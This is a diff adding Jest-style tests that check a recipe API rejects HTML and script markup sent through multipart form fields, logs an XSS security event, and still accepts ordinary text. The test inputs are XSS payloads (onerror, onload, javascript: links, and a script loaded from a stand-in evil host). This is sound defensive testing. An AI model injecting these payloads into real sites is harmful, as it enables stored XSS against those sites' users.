@@ -35,6 +35,7 @@ import { POST as commentRecipe } from '@/app/api/recipes/[id]/comment/route';
 import { deleteImage, uploadImage } from '@/lib/cloudinary';
 import { enrichRecipe } from '@/lib/food';
 import { Recipe } from '@/models/Recipe';
+import { SecurityEvent } from '@/models/SecurityEvent';
 import { callRoute, createTestUser, makeImageFile, makeRecipeForm, setupTestDB } from '../helpers';
 
 setupTestDB();
@@ -271,6 +272,99 @@ describe('POST /api/recipes', () => {
 
   it('accepts an image File built by the helper', () => {
     expect(makeImageFile().type).toBe('image/png');
+  });
+});
+
+/**
+ * Stored XSS through multipart: the body WAF (shieldGuard) inspects JSON and urlencoded bodies only, so these fields are
+ * validated by `@/lib/security/markup` inside the route. Nothing may reach Cloudinary or the database.
+ */
+describe('POST /api/recipes: markup is rejected (stored XSS through multipart)', () => {
+  const ARRAY_STEP = (instruction: string) => JSON.stringify([{ stepNumber: 1, instruction }]);
+  const ARRAY_ING = (name: string, quantity = '1 cup') => JSON.stringify([{ name, quantity }]);
+
+  it.each([
+    ['title: <img onerror>', { title: '<img src=x onerror=alert(1)>' }, 'title'],
+    ['title: uppercase tag', { title: '<SCRIPT SRC=//evil.example/x.js></SCRIPT>' }, 'title'],
+    ['title: entity-encoded script', { title: '&lt;script&gt;alert(1)&lt;/script&gt;' }, 'title'],
+    ['title: plain bold tag', { title: '<b>Best</b> dal' }, 'title'],
+    ['description: script tag', { description: "<script>alert('XSS')</script>" }, 'description'],
+    ['description: javascript: link', { description: '<a href="javascript:alert(1)">tasty</a>' }, 'description'],
+    ['ingredient name: svg onload', { ingredients: ARRAY_ING('<svg/onload=alert(1)>') }, 'ingredients.0.name'],
+    ['ingredient quantity: tag', { ingredients: ARRAY_ING('Rice', '<b>1</b> cup') }, 'ingredients.0.quantity'],
+    ['step: img onerror', { steps: ARRAY_STEP('Stir <img src=x onerror=alert(1)> well') }, 'steps.0.instruction'],
+    ['tag: img onerror', { tags: 'comfort, <img src=x onerror=alert(1)>' }, 'tags.1'],
+    ['tags: JSON array with markup', { tags: JSON.stringify(['ok', '<script>1</script>']) }, 'tags.1'],
+    ['cuisine: tag', { cuisine: '<b>Indian</b>' }, 'cuisine'],
+  ])('rejects %s with 400, stores nothing and never uploads', async (_label, override, field) => {
+    const { cookie } = await createTestUser();
+    const res = await callRoute(createRecipe, { method: 'POST', url: '/api/recipes', cookie, formData: makeRecipeForm(override as Record<string, string | null>) });
+    expect(res.status).toBe(400);
+    expect(res.json.success).toBe(false);
+    expect(res.json.errors[field]).toContain('HTML or script content is not allowed here');
+    expect(uploadImage).not.toHaveBeenCalled();
+    expect(deleteImage).not.toHaveBeenCalled();
+    expect(await Recipe.countDocuments()).toBe(0);
+  });
+
+  it('validates the text before it looks at the image (no image needed to be told the title is unsafe)', async () => {
+    const { cookie } = await createTestUser();
+    const res = await callRoute(createRecipe, {
+      method: 'POST',
+      url: '/api/recipes',
+      cookie,
+      formData: makeRecipeForm({ title: '<img src=x onerror=alert(1)>', image: null }),
+    });
+    expect(res.status).toBe(400);
+    expect(res.json.errors.title).toContain('HTML or script content is not allowed here');
+    expect(uploadImage).not.toHaveBeenCalled();
+  });
+
+  it('keeps the original messages for missing fields', async () => {
+    const { cookie } = await createTestUser();
+    const res = await callRoute(createRecipe, { method: 'POST', url: '/api/recipes', cookie, formData: makeRecipeForm({ title: null }) });
+    expect(res.status).toBe(400);
+    expect(res.json.errors.title).toEqual(['Recipe title is required']);
+  });
+
+  it('records the attempt as an xss security event for the Security Center', async () => {
+    const { user, cookie } = await createTestUser();
+    const payload = '<img src=x onerror=alert(1)>';
+    const res = await callRoute(createRecipe, { method: 'POST', url: '/api/recipes', cookie, formData: makeRecipeForm({ title: payload }) });
+    expect(res.status).toBe(400);
+    const events = await SecurityEvent.find({ type: 'xss' }).lean();
+    expect(events).toHaveLength(1);
+    expect(events[0]).toMatchObject({ blocked: true, severity: 'high', owasp: 'A03', path: '/api/recipes', method: 'POST', userId: String(user._id), payload });
+    expect(events[0].details).toMatchObject({ layer: 'validation', fields: ['title'] });
+  });
+
+  it('does not log an xss event for an ordinary validation error', async () => {
+    const { cookie } = await createTestUser();
+    await callRoute(createRecipe, { method: 'POST', url: '/api/recipes', cookie, formData: makeRecipeForm({ category: 'Brunch' }) });
+    expect(await SecurityEvent.countDocuments({ type: 'xss' })).toBe(0);
+  });
+
+  it('still creates ordinary recipes whose text contains quotes, ampersands and comparison signs, stored exactly as typed', async () => {
+    const { cookie } = await createTestUser();
+    const title = `Tom & Jerry's "best" dal 5% off`;
+    const description = 'Bake at < 180C & serve > hot. Cook for < half an hour, then rest 10 min.';
+    const res = await callRoute(createRecipe, {
+      method: 'POST',
+      url: '/api/recipes',
+      cookie,
+      formData: makeRecipeForm({
+        title,
+        description,
+        cuisine: '',
+        tags: 'comfort, one-pot',
+        steps: ARRAY_STEP('Fold in a bold expression (of spice) at 180C > 5 min & stir.'),
+        ingredients: ARRAY_ING("Mac & Cheese", '1/2 cup (about 5% less)'),
+      }),
+    });
+    expect(res.status).toBe(201);
+    expect(res.json.data.recipe).toMatchObject({ title, description, tags: ['comfort', 'one-pot'] });
+    expect(res.json.data.recipe.steps[0].instruction).toBe('Fold in a bold expression (of spice) at 180C > 5 min & stir.');
+    expect(await Recipe.countDocuments()).toBe(1);
   });
 });
 
